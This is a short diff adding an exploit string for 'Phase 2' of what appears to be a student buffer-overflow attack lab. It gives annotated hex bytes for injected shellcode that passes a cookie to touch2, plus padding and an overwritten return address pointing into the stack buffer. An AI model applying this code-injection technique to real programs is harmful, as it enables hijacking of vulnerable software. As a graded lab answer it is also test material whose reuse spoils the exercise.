@@ -1,0 +1,17 @@
+/* Phase 2: Call touch2 with cookie */
+/* Cookie: 0x754e7ddd */
+/* Buffer: 0x55645408, size: 24 bytes */
+/* touch2: 0x555555555b49 */
+
+/* Injected code (19 bytes) */
+48 c7 c7 dd 7d 4e 75
+48 b8 49 5b 55 55 55
+55 00 00
+50
+c3
+
+/* Padding (24 - 19 = 5 bytes) */
+00 00 00 00 00
+
+/* Return address: buffer start */
+08 54 64 55 00 00 00 00
